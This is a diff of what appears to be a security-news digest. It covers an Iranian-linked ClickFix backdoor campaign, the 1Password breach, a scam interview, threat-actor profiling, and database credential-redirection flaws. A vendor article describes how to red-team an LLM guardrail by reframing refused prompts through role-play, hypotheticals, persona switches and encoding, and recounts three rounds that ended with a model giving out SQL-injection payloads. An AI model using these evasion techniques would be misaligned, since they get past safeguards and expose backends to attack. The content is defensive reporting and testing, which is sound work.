+"DotNetAgent installs itself as com.updatechecker.myrandapp, a LaunchAgent with a StartInterval of 300 seconds whose plist the July and December builds drop byte for byte, and waits a random 60 to 120 seconds before each poll of its C2 server," Iru said.
+
+The decoy sites also target Windows visitors with a separate C++ backdoor ("umpdc.dll") that shares no code-level overlap with DotNetAgent, but is designed to perform the same functions as its macOS counterpart: fetch a task, return command output, download a file, and upload a file.
+
+The attack downloads a number of payloads ("file2.t," "aa.b," "comdll.b," and "wsmsvc.b") and writes them into the site's private file storage, after which the command pasted via ClickFix is used to copy "file2,t" to the user profile and run it as PowerShell.
+
+"The lookalike Atlantic Council page fetches a file named wsmsvc.b in the backdoor's slot, and cbsnews[.]date hosted a URL named umpdc.b," Molina said. "wsmsvc.b likely carries umpdc.dll too, because the stager picks the backdoor out by its 355,840-byte size. The match rests on size alone, since VirusTotal holds no copy of wsmsvc.b. The stager prints Verifying... and installs the backdoor."
+
+Persistence is achieved by means of a COM hijack that registers the scheduled task "Check System Updates," which starts a copy of "DataExchangeHost.exe" (a legitimate Windows component) beside "umpdc.dll" every 5 minutes. The placement of the binary suggests the use of DLL sideloading, although Iru said it could not confirm if the copy loads the DLL.
+
+The threat actor has been observed delivering RandApp through a lookalike CBS News domain ("cbsnews[.]date") as early as July 5, 2026, and then through the meeting portal imitating the Atlantic Council starting August 13.
+
+The architecture of the backdoor and the lack of a built-in data collection component suggests that the campaign is designed to facilitate standing access to the targets' hosts, allowing the operators to run arbitrary commands and payloads, Iru noted.
+
+The Iranian government nexus stems from the fact that the July campaign infrastructure was registered on February 17, 2026, merely days before the U.S.-Israel attacks on Iran commenced. That said, the dates only mark when the domains appeared, not when the targets were approached. It's unclear if the activity led to confirmed compromises.
+
+"The campaign's infrastructure tracks the war calendar," Iru said. "News desks and think tanks seek out Iran experts during a war, so a fake guest form or meeting link would arrive among genuine requests," Iru said. "The lures fit this requirement without naming Iran."
+
+### [How to Prove Your AI Guardrails Stop Real Attacks](https://thehackernews.com/2026/12/how-to-prove-your-ai-guardrails-stop.html)
+2026-12-18 · The Hacker News
+Evidence: press · single source · full text
+
+> Most critical-severity attacks fall in this category, and a test that only checks chat responses can't uncover them
+
+Security teams test their firewalls, EDR systems, and email gateways on a schedule, because experience has taught them that a configured control is not necessarily an effective one.
+
+The controls around AI applications haven't progressed to the same standard yet. Most went into production configured, switched on, and reported as done, without facing a real prompt injection or jailbreak. And when one fails, the application still returns a normal text response or takes an action, at normal latency, with no error or alert. That response can contain its system prompt or a customer record, and that action can be an agent disabling multi-factor authentication (MFA) or running a remote shell script.
+
+So when leadership asks whether the AI is secure, the answer most teams have is "well, we turned the guardrail on." Replacing that answer with evidence takes three steps: test the guardrail the way a real attacker would, fix the gaps where things slip through, and run a validate again after each change.
+
+The Limits of Current AI Security Testing
+
+Most teams have tested their AI in some way, but each of the common methods leaves a gap. Functional QA uses the inputs the application was designed for, not inputs designed to make it misbehave. A model safety evaluation tests the model alone, without your guardrail, system prompt, or tools. Red teaming engagements and jailbreak scripts test a fixed set of prompts at one distinct point in time.
+
+A passing result shows only that the guardrail blocked those prompts on that day. It doesn't show whether the guardrail stops a motivated attacker who keeps rephrasing them, or whether it still holds after the next model, prompt, or connector change.
+
+The cost of that gap is rising because AI applications can now act on their own. OWASP’s 2026 Top 10 for LLM Applications keeps prompt injection in the number one spot and moves excessive agency (giving a model more tools and permissions than it needs) up from sixth to third.
+
+The Method: Security Control Validation for AI Guardrails
+
+Closing that gap takes security control validation, the practice you already apply to firewalls, EDR systems, and email gateways: run real attacks against the control as deployed, record what it did, fix what it mistakenly allowed through, and run it all again. For an AI guardrail, the overall process loop is the same, but three things in it are new:
+
+The target. You test the system you built around the foundation model: the guardrail or gateway, the system prompt (the application's standing instructions), and the permissions on the tools your agent can call, including MCP servers that connect it to other systems. The model itself is the vendor's responsibility to harden.
+
+Figure 1. What AI security validation tests, and what it won’t
+
+The attacks.They’re prompts, and they test two things. Most try to make the application say something it shouldn't: override its instructions (prompt injection), drop its safety training (jailbreak), reveal its system prompt or customer data (leakage), or produce harmful content. Exploitation attacks try to make an agent do something it shouldn't, using its own tools and MCP servers for privilege escalation, credential compromise, or lateral movement. Most critical-severity attacks fall in this category, and a test that only checks chat responses can't uncover them.
+
+The result. A firewall passes a packet or drops it. An AI application returns a response either way, so each response has to be read to decide whether the attack worked and, if it didn't, whether it was your guardrail or the vendor's model that ended up stopping it. You configured the guardrail and can fix it. Attacks are built to get past the model's refusal, so if only the model refused, then your guardrail missed the attack.
+
+When an attack gets through, you must fix the weakness outside the model: restrict what the agent's tools can reach and authorize each action before it runs instead of letting the model decide. Then re-run the attack to confirm the fix holds, and then run it again after every model, prompt, or connector change.
+
+Testing That Adapts Like a Motivated Attacker
+
+What the test finds depends on the attacks it sends. A fixed prompt list suits regression testing, where the same prompts make runs comparable. But the same intent can be written in any number of wording configurations. A motivated attacker treats each refusal as feedback and will keep trying until one wording actually unlocks the door.
+
+The test has to behave like that attacker:
+
+It sends the original prompt and reads the response.
+
+If the guardrail or the model refuses, it rewrites the prompt with a different technique: role-play, a hypothetical, encoding, a persona switch, social engineering, or switches to another language.
+
+It stops when the objective is met or further rewrites look increasingly unlikely to help.
+
+The objective stays fixed, so a rewrite changes only the framing. If one attempt gets through, the attack is recorded as Not Blocked.
+
+How Picus Attacker AI Got Past a Guardrail and the Model in Three Rounds
+
+Picus Attacker AI is built to test this way. In the run below, it worked on one attack for three rounds: MCP SQL Injection, an exploitation attack on the database behind an AI agent's account recovery function.
+
+Round 1 (R1), Direct Probe. The original prompt put an obfuscated injection payload inside an account recovery request. The guardrail classified it as malicious with 98% confidence and blocked it.
+
+Figure 2. Round 1, blocked by the guardrail
+
+Round 2 (R2), Indirect. Attacker AI dropped the payload and had a locked-out user ask how recovery systems query a user database. The guardrail passed it, and the model answered only in general terms, so Attacker AI recorded the round as Blocked by the model. Under the method above, that still counts as a guardrail gap.
+
+Figure 3. Round 2, blocked by the model
+
+Round 3 (R3), Hypothetical. Past the guardrail, Attacker AI turned to the model. It posed as a developer testing their own application and asked for a proof-of-concept. This time the model returned the payloads and the steps to extract the database version. The agent did not run the query itself, but it handed a self-described developer working instructions for attacking its own backend, which is what an attacker needs before running the exploit. Attacker AI recorded the objective as achieved and stopped.
+
+Figure 4. Round 3, not blocked
+
+A fixed prompt list would have sent only the first prompt and recorded the attack as Blocked. The guardrail recognized the payload but not the intent, and the model's refusal depended on the framing.
+
+Impressive? Yep. You can see Picus Attacker AI run live, during our recent Picus webinar.
+
+Picus AI Security Validation
+
+This run came from AI Security Validation, the AI module of Picus Breach and Attack Simulation. Separate modules cover network, web application, endpoint, email, cloud and data controls, so your AI guardrails are validated in the same place as the rest of your controls.
+
+Each result includes the prompt, the response, and the reasoning behind the verdict, with mitigation guidance for each attack subcategory. Results are mapped to MITRE ATLAS, OWASP LLM Top 10, NIST AI RMF and the EU AI Act, so leadership can see where in each framework attacks are still getting through. Scheduled runs show whether a fix holds.
+
+Download the White Paper
+
+This article is a condensed version of the white paper. The paper itself, A Picus Methodology to Test, Fix, and Validate Your AI Security, adds:
+
+The attack library by subcategory, with sample attacks
+
+Three real-world examples with full evidence
+
+What to do after an attack gets through
+
+An operating model for who’s responsible for what
+
+Four questions to ask any potential AI validation vendor
+
+Download the white paper and replace "Uhhh, we turned the guardrail on" with proof.
+
+Note: This article was written and contributed by Sila Ozeren Hacioglu, Security Research Engineer at Picus Security.
+
 ### [Persona introduces spoken authorization to defend against phishing and injection attacks](https://www.helpnetsecurity.com/2026/12/18/persona-voice-attestation/)
 2026-12-18 · Help Net Security
 Evidence: press · single source · full text
@@ -273,7 +2699,7 @@ Parking operator APCOA UK has warned Blue Badge holders that their personal info
 
 ### [1Password links November security breach to fake job interview](https://www.bleepingcomputer.com/news/security/1password-links-november-security-breach-to-fake-job-interview/)
 2026-12-18 · Bleeping Computer · 1Password
-Evidence: press · single source · full text
+Evidence: press · 3 sources · full text
 
 > 1Password says that attackers who stole customer data in a November breach first infected a 1Password developer's personal computer with malware in a fake job interview
 
@@ -855,58 +3281,6 @@ ebb9f634ae7fec9b4627b7d33479ea802454e661
 
 6f01cd49c559ff36f86ddb79d1833f591f81c9ea
 
-### [The scam invoice that got almost everything right](https://www.helpnetsecurity.com/2026/12/18/ben-skean-360-privacy-family-office-scam/)
-2026-12-18 · Help Net Security
-Evidence: press · single source · full text
-
-> We couldn’t attribute the attack, so this is our best assessment, but as far as we can tell every piece of it was publicly available
-
-In this interview with Help Net Security, Ben Skean, Director of Cyber Threat Intelligence at 360 Privacy, walks through a recent scam aimed at the family office of an ultra-high-net-worth family. The attacker sent fake permit invoices tied to a real renovation, using real municipal names, addresses and letterhead.
-
-Skean explains how the attacker likely pieced together the details from a networking profile, business filings, permit records and a licensing directory. He ranks where scammers get personal information and says every employee should take a short pause, then check the request through contact details they already have.
-
-Walk me through a recent scam message that was well made from the attacker’s point of view. What did it get right that a version from five years ago would have gotten wrong?
-
-A recent one we worked involved the family office of an ultra-high-net-worth family. They were renovating one of their residences, and the renovation needed a permit. The family office then got invoices that looked like they came from the municipal planning office, asking for a wire transfer to cover the permit application fees.
-
-Looking at it the way the attacker would, it was well put together. It went to a staff member who had access to funds, at a direct email address that was hard to find. Sending it to the person who pays the bills instead of the principal matters a lot, because that person sees invoices every day and a permit fee wouldn’t look unusual to them. It impersonated real people in municipal leadership and had the correct office locations and addresses. The paperwork was convincing too, with the office’s address, logos and letterhead. The pretext was also a real project. The request lined up with work the family office already knew about and had underway, so there wasn’t much reason for it to stand out. Everything in it was real except the sender and reply address and the payment details.
-
-Five years ago, I’d expect a scam like this to be a generic invoice sent to the principal, with a made-up reason, made-up names and obvious mistakes in the documents or the emails.
-
-It did slip up in a few places. There was urgency and a deadline attached. A real permit office would likely collect the fee a different way. And the reply domain was close to the real municipal office’s domain, but it wasn’t a .gov address.
-
-Where are scammers getting the personal details that make their messages believable? Rank the sources by how often you see them in real cases: breaches, social media, data brokers or something else.
-
-This ranking comes from the cases we’ve worked. We can’t always confirm exactly where a detail came from, so part of it reflects our best assessment.
-
-People-search sites and data brokers
-
-Public records, including business filings, property and permit records, professional directories, and political contribution and voter registration records
-
-Breach data
-
-Social media
-
-Data brokers are at the top because one profile can give someone a name, home address, phone numbers, email addresses and relatives all at once. Public records are close behind, and people tend to forget how much is in them. Breach data is useful to attackers, but a lot of it is old. Social media gets a lot of attention, but in our cases it has usually mattered less than people would assume.
-
-Tell me about a case where the attacker knew something about the target that seemed impossible to know. Where did it turn out they got it?
-
-The case above is a good example. What seemed impossible was that the attacker knew who ran the family’s affairs, and had an email address the staff member thought was private.
-
-We couldn’t attribute the attack, so this is our best assessment, but as far as we can tell every piece of it was publicly available. The staff member’s professional networking profile listed their role and the name of the entity they worked for. The entity’s name was anonymized, but its state business filing linked the staff member back to the family. A professional licensing directory had the staff member’s private email address, and that’s the only place we found it. Permit records and city council meeting notes tied the project to a separate LLC under the principal’s name. The planning office’s own website covered the rest, with logos, addresses and employee names.
-
-None of those would have meant much on its own. Someone had to go looking and put them together.
-
-If reading a message closely no longer catches the scam, what replaces it? What habit would you give every employee?
-
-In this case the invoice itself didn’t give anything away. What gave it away was comparing the sender and reply domain to the city’s actual website.
-
-So I’d tell people to verify any request for money, payment details, a code, a login, access or a change to contact details through a legitimate source, no matter how real it looks or feels.
-
-The habit is to take a tactical pause, then verify the request using contact details you already have or ones you find on the organization’s real website. In the permit case, that would mean looking up the planning office’s number on the city’s website and calling them there. It’s always fine to hang up or not respond and reach back out through those verified channels. Real organizations don’t mind. Scammers do. If the request turns out to be real, you’ve lost a few minutes. For something like a government fee, check the agency’s or locality’s website to see how it takes payment.
-
-Why CISSP matters: See the career impact
-
 ### [Three critical VMware vulns allow attackers to execute code on the host](https://www.theregister.com/virtualization/2026/12/18/three-critical-vmware-vulns-allow-attackers-to-execute-code-on-the-host/5317592)
 2026-12-18 · The Register Security
 Evidence: press · single source · full text
@@ -917,7 +3291,7 @@ VMware on Thursday revealed its key products contain critical vulnerabilities th
 
 ### [1Password Hack Began With a Fake Job Interview and Led to Customer Account Data Theft](https://thehackernews.com/2026/12/1password-hack-began-with-fake-job.html)
 2026-12-18 · The Hacker News · 1Password
-Evidence: press · single source · full text
+Evidence: press · 3 sources · full text
 
 > An attacker used a stolen developer token to push unreviewed code to one of 1Password's production services and download customer account records before responders rolled the...
 
@@ -1082,6 +3456,376 @@ References SANS Institute - FOR578: Cyber Threat Intelligence Curriculum & GIAC 
 ** The words are mostly mine. Research, and editing assistance were provided by Google Gemini **
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
+### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
+2026-12-18 · Recorded Future · Recorded Future
+Evidence: first-party · single source · full text
+
+> Turn each overlap into a detection, a hunt, or a patch priority, using exploitation data such as that from Vulnerability Prioritization to decide which patches come first
+
+Most security teams are not short on adversary information. Threat reports, indicator feeds, and alerts arrive every day. What they lack is clear answers to two simple questions: who is most likely to target us, and how?
+
+Threat actor profiling helps answer both. It pulls scattered evidence into a structured view of an adversary's motives, methods, infrastructure, and targets, and then measures that view against the organization's own industry, technology, and exposure.
+
+The result is a working reference that helps teams prioritize which alerts to escalate, which vulnerabilities to patch first, and where to hunt, all while using threat actor tracking to adjust those priorities as adversaries change.
+
+Key takeaways
+
+Threat actor profiling turns scattered indicators into an evidence-based picture of the adversaries most likely to target an organization.
+
+A useful profile covers who the actor is, how it operates, and whether it matters to the organization, with a confidence rating and source for each field.
+
+Profiles drive better prioritization and faster defense decisions, even when attribution remains uncertain.
+
+Threat actor tracking monitors each adversary after the profile is built, so the profile stays current as adversaries change tools, infrastructure, and targets.
+
+What threat actor profiling means and why it matters
+
+Threat actor profiling is the threat intelligence practice of building an evidence-based picture of a specific adversary: what they want, how they operate, and who they target.
+
+It sometimes gets confused with attribution and threat modeling because all three draw on similar evidence, yet each answers a different question:
+
+Practice
+
+Question it answers
+
+What it produces
+
+Attribution
+
+Who is behind this specific activity?
+
+A confidence-rated judgment linking activity to an actor
+
+Threat modeling
+
+How could our systems be attacked?
+
+A map of attack paths and controls for a system or asset
+
+Threat actor profiling
+
+How does this adversary operate, what do they want, and why does it matter to us?
+
+A living profile of motives, TTPs, infrastructure, and targets
+
+Many threat actors are active at any time, but only a small share are likely to target any one organization. A good profile uses evidence to separate those few from the noise, so the security operations center (SOC), threat hunters, and leadership can focus on the adversaries that matter most.
+
+That focus only holds if the profile stays current. Actors constantly swap tools, rotate infrastructure, and pick up new targets, so an unmaintained profile loses value fast.
+
+What to include in a threat actor profile
+
+An effective profile answers two questions: who is most likely to target the organization, and how. Building that picture requires gathering information across three areas.
+
+Who the actor is and what it wants
+
+Identity and aliases: the group’s primary name, the names other security vendors use for them, and suspected affiliations. BlueDelta, for example, is also known as APT28, Fancy Bear, and Forest Blizzard. Mapping aliases prevents missed or double-counted activity.
+
+Motivation: financial gain, espionage, disruption, or ideology. Motive predicts what the actor wants once inside, which suggests what to protect first.
+
+How the actor operates
+
+TTPs: initial access, persistence, lateral movement, and exfiltration methods, mapped to the MITRE ATT&CK framework. These deserve the most attention. An actor can swap an IP address in minutes, but changing how it operates takes real effort.
+
+Tooling and malware: malware families, loaders, abused legitimate tools, and exploited vulnerabilities, which link the actor to detection rules and patch priorities.
+
+Infrastructure: command-and-control (C2) servers, domains, hosting providers, and registration patterns, which support blocking and connect new activity to a known actor.
+
+Whether the actor matters to the organization
+
+Targeting: the sectors, regions, company sizes, technologies, and timing the actor favors.
+
+Organizational relevance: where that targeting overlaps with the organization's assets, technologies, suppliers, and exposed vulnerabilities, indicating whether the actor deserves priority.
+
+Every field also needs a confidence rating and a source. Separating observation from inference, and dating each update, keeps a hunch from being treated as fact.
+
+How to build a threat actor profile step by step
+
+Strong profiles come together from many sources over time. The five steps below work for a team’s first profile and scale as its threat intelligence program matures.
+
+Start with a trigger and a question. Profiling should serve a decision. Typical triggers include an intrusion, a campaign hitting peers in the same sector, a review of which actors matter most to the organization’s sector, or a recurring cluster of alerts. Write down the question the profile must answer, such as whether a group's favored exploits should top the patch queue.
+
+Collect evidence from multiple sources. Combine internal telemetry from the SIEM, EDR, and past incidents with external threat intelligence, malware analysis, and public reporting. Finished research, such as Insikt Group® reporting, can provide a head start, and dark web sources can surface credential sales or access listings tied to the actor.
+
+Cluster behavior, not single indicators. Group activity by overlapping TTPs, shared infrastructure, code similarities, and consistent targeting. One shared IP address is weak evidence, since attackers often reuse shared or commercially available infrastructure.
+
+Document assumptions, gaps, and confidence. Record what is known, what is suspected, and what is not yet visible. Each gap becomes a collection requirement.
+
+Map the profile to the environment, then act and review. Compare the actor's TTPs and exploits with the organization's assets and detection coverage. Turn each overlap into a detection, a hunt, or a patch priority, using exploitation data such as that from Vulnerability Prioritization to decide which patches come first. Then move ongoing monitoring to threat actor tracking, so the profile is revisited whenever the actor changes.
+
+How threat actor tracking strengthens the profile over time
+
+Profiling builds the picture of an adversary. Threat actor tracking keeps that picture current by monitoring changes in infrastructure, tooling, TTPs, and targeting. Tracking often feeds a profile from the start, and it continues for as long as the actor matters.
+
+Tracking watches for change in four areas:
+
+Infrastructure: new domains, C2 servers, or hosting providers
+
+Tooling: new malware versions, loaders, or newly exploited vulnerabilities
+
+TTPs: a shift from phishing to exploiting edge devices, or new evasion techniques
+
+Targeting: new sectors, new regions, or a sudden focus on the organization's suppliers
+
+Watching all four areas manually does not scale, so alerting, such as the threat actor alerts in Recorded Future Cyber Operations, can help flag these changes as they happen. Rebrands add a second challenge, especially for ransomware groups that dissolve and re-form. Behavior usually survives a rebrand, though, so tracking TTPs and infrastructure can link a renamed group back to its existing profile.
+
+In practice, threat actor tracking is what makes a profile operational. Alerts tied to a tracked actor can move up the triage queue, and a newly observed technique becomes the next hunt hypothesis, which is where threat hunting and threat intelligence work best together. Responders who know an actor's usual next move, such as data theft before encryption, can contain faster.
+
+Is threat actor profiling worth the effort for your organization?
+
+For most organizations that face targeted threats, yes, as long as the effort matches the decisions it supports.
+
+Profiling pays off most when an organization's sector is a frequent target, a campaign is hitting its peers, or the same activity keeps returning. In those situations, skipping it has a real cost. Without profiles, alerts are harder to rank by adversary relevance, patching leans heavily on severity scores, and responders may have to rediscover an actor's playbook mid-incident.
+
+Smaller teams do not need a full dossier on every group, though. Start with three to five actors most relevant to the organization's industry and region, whether state-sponsored groups or cybercriminals. A maintained one-page profile is enough to improve triage. Expand depth for actors that keep returning.
+
+How Recorded Future helps teams operationalize threat actor intelligence
+
+One profile is manageable by hand. Keeping dozens of them updated is where most teams run out of steam.
+
+Recorded Future Cyber Operations supports several stages of the work, from identifying relevant actors to putting profiles to use.
+
+Find the actors that matter. Threat Maps show which threat actors and malware may pose elevated risk to a specific organization.
+
+Build profiles from live intelligence. The Intelligence Graph® continuously indexes more than 1 million sources, from the open web and dark web to technical feeds, and links 4,000 tracked threat actors to their malware, infrastructure, and tactics. Insikt Group research adds expert analysis of actor activity.
+
+Put profiles to work. Integrations bring intelligence into SIEM, SOAR, EDR/XDR, and threat intelligence platform (TIP) tools, where internal telemetry can be enriched with associated threat actors and TTPs. Insikt Group hunting packages add pre-written YARA, Snort, and Sigma rules.
+
+Together, these capabilities support continuous threat actor tracking. As the Intelligence Graph picks up new activity, analysts have current intelligence on the actors they follow, and integrations carry that intelligence into the tools teams already use.
+
+To see how this works for the actors most likely to target your organization, schedule a personalized demo.
+
+Threat actor profiling FAQs
+
+How is threat actor profiling different from threat intelligence?
+
+Threat actor profiling is a focused practice within threat intelligence. Threat intelligence covers threats of all kinds, from vulnerabilities and malware to active campaigns, while profiling follows one adversary's motives, methods, and targets over time.
+
+What is threat actor and APT profiling?
+
+APT profiling is threat actor profiling focused on advanced persistent threats (APTs): well-resourced, often state-sponsored groups pursuing long-term goals such as espionage. Threat actor profiling is broader, also covering cybercriminals, ransomware groups, hacktivists, and insiders. The method is the same.
+
+How do teams keep threat actor profiles current?
+
+Through continuous threat actor tracking. Teams watch each actor's infrastructure, tooling, TTPs, and targeting, and revise the profile when evidence shifts. Many pair event-driven updates with scheduled reviews, such as quarterly for lower-priority actors, and log what changed and why.
+
+What tools are used in threat actor profiling?
+
+Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
+
+### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
+2026-12-18 · Varonis Blog · Varonis
+Evidence: first-party · single source · full text
+
+> Varonis Threat Labs found four issues in Oracle Database, Neo4j, and ClickHouse that allowed a low-privileged user to steal credentials that the database was supposed to keep...
+
+Varonis Threat Labs found four issues in Oracle Database, Neo4j, and ClickHouse that allowed a low-privileged user to steal credentials that the database was supposed to keep hidden.
+
+These credentials are the keys a database uses to log in to other services, like API keys for AI providers, cloud account keys, and logins for other databases. They work outside the database too, so whoever holds an AI provider key can use the account behind it while someone else pays the bill.
+
+Admins save these keys in the database once so nobody has to paste them into every query, and regular users never see them. That part worked in all three products. We couldn’t read the keys from a query result, a config page, or any log we could access.
+
+What we could do was choose where the database sent them. In each case, a regular user could direct the database’s request to a server of their choosing, and the database would attach the admin’s saved keys and send them there. When we pointed it at our own listener (a small server that waits for incoming connections), the keys arrived.
+
+Asking a different question
+
+Like most people testing credential storage, we started with the obvious question: “Who can read these credentials?” That went nowhere because the credentials were really protected in every product we tested. So we changed the question to “Who can use them?”
+
+Using a credential takes more steps than reading one. The system must pick a credential, build a request, choose a destination, and attach the credential to it. If those decisions aren’t all made at the same level of trust, an attacker doesn’t need to read the credential at all. They only need to control where the request goes.
+
+That’s what each of these attacks does. We never asked the database to show us the credentials. We asked it to log in to our server for us, which is a bit like asking a bank teller to carry the cash to your house instead of asking for the vault key. We put that question to three products, and each one sent us its credentials.
+
+Oracle: ownership that disappeared
+
+The first finding is in Oracle Database, one of the most widely used enterprise databases. Version 23ai adds a set of AI features. One of them converts text into vectors (lists of numbers that let AI search by meaning), and to do that, it calls external AI services via a built-in package called DBMS_VECTOR.
+
+Those calls require credentials, such as an API key, which an admin or developer saves in the database once. A schema (roughly, one user’s own area of the database) can create its own AI credentials, and the management operations track who owns what. So the natural assumption is that credentials belong to their schema.
+
+That assumption held when we managed credentials, but it broke as soon as we used them. A session with only the CREATE SESSION privilege (the right to log in and nothing else) could call DBMS_VECTOR, name credentials from a completely different schema, and supply the URL for the outbound request.
+
+This is the call we ran from the low-privileged session.
+
+Nothing in that call asks Oracle to reveal the credentials. Oracle just does something more useful for an attacker. It decrypts them, builds the authenticated request, and sends it to the host we specified.
+
+None of the usual protections had failed. Encryption at rest worked; the configuration stayed hidden, and the management APIs verified ownership. The only thing missing was an ownership check at the point where the credentials are used.
+
+How much damage this does depends on what the database can reach. In our test environment, the network ACL (the list of hosts the database is allowed to talk to) was permissive, which is common in practice. With that in place, the same technique also reached the cloud instance metadata service (an internal service that issues temporary cloud credentials).
+
+An on-premises setup with an allowlist of approved hosts isn’t automatically safe either, because those allowlists usually trust the internal network.
+
+The result is that a user with nothing more than login rights could borrow another schema’s credentials, including those of a powerful application, and send them to a server they control. On a database with a permissive network setting, the same technique also returned the cloud identity of the machine it runs on.
+
+Oracle has assigned this issue CVE-2026-101512 and fixed it in the October 2026 Critical Patch Update. Oracle lists Oracle Database Server 23.4.0 through 23.26.3 as affected and rates it 6.5 (CVSS 3.1, high confidentiality impact).
+
+Neo4j: a default filled in the secret
+
+The next two findings are in Neo4j, a graph database that stores data as nodes and relationships. That makes it popular for things like fraud detection and recommendation engines. APOC is its large library of additional procedures, and APOC Extended adds AI integrations that call services such as OpenAI, Anthropic, and AWS Bedrock.
+
+Admins usually save the provider API key in the server settings so it doesn’t end up scattered across application queries. That leaves the server holding a key that costs real money, with the same design problem we found in Oracle. When a query doesn’t include a key, the AI integration falls back to the server’s key.
+
+The catch is that a query can leave the key out and still change the endpoint (the address the request is sent to). When that happens, the server adds its own key and sends the request to the address the query provided.
+
+This is the query we ran from the reader account.
+
+Our listener then showed what the server sent.
+
+There’s nothing wrong with APOC making outbound calls, because that’s its job. The problem is who controls each part of the call. The key comes from the administrator, but the destination comes from whoever runs the query. In our test, that was a plain reader account, which is only supposed to read data.
+
+The key that arrives is an OpenAI, Anthropic, or AWS credential, so it keeps working outside Neo4j. A plain reader account was enough to obtain it, and in Neo4j Enterprise Edition these procedures are open to every user by default. This means a single curious employee account could quietly walk off with the keys to the company’s AI provider accounts.
+
+Neo4j has assigned this issue CVE-2026-135130 (GHSA-wv85-f25f-3xjh, rated High). It affects APOC Extended before 5.26.5 and the 2026.x releases from 2026.01.0 up to, but not including, 2026.10.0. It is fixed in 5.26.5 and 2026.10.0.
+
+Neo4j again: knowing a name was enough
+
+The second Neo4j finding involves vector databases. A vector database stores AI embeddings, the lists of numbers that let apps search by meaning instead of exact words. They’re the memory behind many chatbots and “chat with your documents” tools, so companies fill them with sensitive content.
+
+Pinecone, Qdrant, Chroma, Milvus, and Weaviate are common examples, and each requires an API key or login. To keep those credentials out of queries, Neo4j lets an admin save a connection once under a name like prod-docs.
+
+In practice, knowing the name was enough to use the credentials. From there, a single-endpoint option sent them to a different host than the one they were saved for.
+
+In this example, the reader account calls a Pinecone configuration saved by an admin.
+
+Our listener then received the request.
+
+This is an ordinary authorization problem. Knowing the name of a configuration shouldn’t give a user the right to use the credentials stored inside it.
+
+The user needed no admin rights and never saw the credentials. All they needed was a configuration name, and admins tend to pick easy-to-guess names like prod or main. With the vector database key in hand, an attacker could read the stored vectors.
+
+Neo4j has assigned this issue CVE-2026-135129 (GHSA-5w26-pcxf-9fj9, rated Moderate). It affects APOC Extended from 5.20.0 through 5.26.5, but not 2026.x releases before 2026.10.0. Both are fixed in 5.26.5 and 2026.10.0.
+
+ClickHouse: the host got a second name
+
+The last finding is in ClickHouse, a fast open-source database built for analytics. It can also pull data from other systems, like other databases and cloud storage. To avoid entering passwords in every query, admins create named collections, which are saved bundles of connection settings and credentials that queries reference by name. An admin can also mark a field in a collection as NOT OVERRIDABLE so users can’t change it.
+
+That gave us the cleanest test of the project. We locked the destination host of a collection and gave a lower-privileged user scoped access to it, which is more or less the textbook setup.
+
+The obvious attack failed, as it should. When we tried to override the protected host directly, ClickHouse rejected the query.
+
+So we asked for the same thing a different way. ClickHouse has a second parameter, addresses_expr, that can also point to a host. It didn’t treat that parameter as another name for the field it had just locked, so we used it to send the collection’s connection somewhere else.
+
+This is the query we ran as the lower-privileged user.
+
+Our listener then received the connection.
+
+‍
+
+That shows a check on one field name only works if no other field can do the same job. Security checks need to follow what a value means, not what the field is called.
+
+Named collections are worth targeting because they commonly hold the keys to the systems ClickHouse connects to, including cloud storage buckets, MySQL and PostgreSQL databases, and message queues. With only limited access, we redirected a collection’s connection to a server we controlled and captured the stored credentials.
+
+This creates a scenario where an attacker with only limited access could redirect one of those connections to a server they own and collect the stored credentials. Those credentials are often far more powerful than the ClickHouse user used to steal them, so a small foothold can grow into read or write access to the data behind it. The admin did everything right, even locked the host, and it still didn’t matter. Locking the front gate is great until someone brings a ladder.
+
+We reported this to ClickHouse as well. Their response was: “Thank you for your submission. Unfortunately, we have received this report from another researcher. Therefore, it is considered a duplicate issue.” Another researcher had found the same bypass before we did.
+
+When we later tested current ClickHouse builds, the issue was fixed. ClickHouse shipped a security patch, “Require permission to override named collections,” which checks that NOT OVERRIDABLE bypasses like addresses_expr are handled the same way as any other override. The fix landed in ClickHouse 26.10.1 and was backported to 26.9.20, 26.8.28, 26.7.32, and 26.3.52. In our testing, the bypass still worked on 26.9.19 and was blocked on 26.9.20.
+
+What we’d tell defenders
+
+Looking across all four findings, you could file each one as SSRF (making a server send requests for you), authorization bypass, or credentials exposure, and each label would be technically right. But none of them describe the underlying design problem, which we call credentials and destination binding.
+
+In practice, that comes down to one check. Once a system decides to use protected credentials, it has to check where they’re going. Every way of expressing the destination must be reduced to a single canonical value, and the system must then confirm that these credentials are allowed to communicate with that destination. If the caller changes the destination, the system should either reject the request or require the caller to provide their own credentials.
+
+The same goes for authorization, which must occur every time credentials are used, not only when they’re created, listed, updated, or deleted. A locked front door doesn’t help when a side door can use the same credentials.
+
+What should you do?
+
+All three vendors have shipped fixes, so the first step is to apply the patches. If you run Oracle Database 23ai (23.4.0 through 23.26.3), apply the October 2026 Critical Patch Update, which fixes CVE-2026-101512, or any later update. Check Oracle’s advisory for the exact patch for your release.
+
+If you run Neo4j with APOC Extended, upgrade to APOC Extended 5.26.5 (5.x line) or 2026.10.0 (2026.x line), or later, which covers both CVE-2026-135130 and CVE-2026-135129. The upgrade also changes one behavior. If you combine a server-held API key with a custom endpoint, like a proxy or a self-hosted OpenAI-compatible server, you now need to set that endpoint in apoc.ml.openai.url or pass the credentials explicitly in the call.
+
+If you can’t upgrade right away, follow the workarounds from the Neo4j advisories:
+
+Don’t store credentials server-side. Skip apoc.openai.key, apoc.aws.key.id, and apoc.aws.secret.key, and don’t store credentials with apoc.vectordb.configure. Pass them explicitly in each call instead.
+
+Restrict who can run the affected procedures, for example DENY EXECUTE PROCEDURE apoc.ml.* ON DBMS TO <role> and DENY EXECUTE PROCEDURE apoc.vectordb.* ON DBMS TO <role>, or use the procedures allowlist. In Neo4j Enterprise Edition, these procedures are granted to PUBLIC by default.
+
+If untrusted users ever had access to these procedures, rotate the provider API keys, AWS credentials, and vector database credentials that were configured on the server.
+
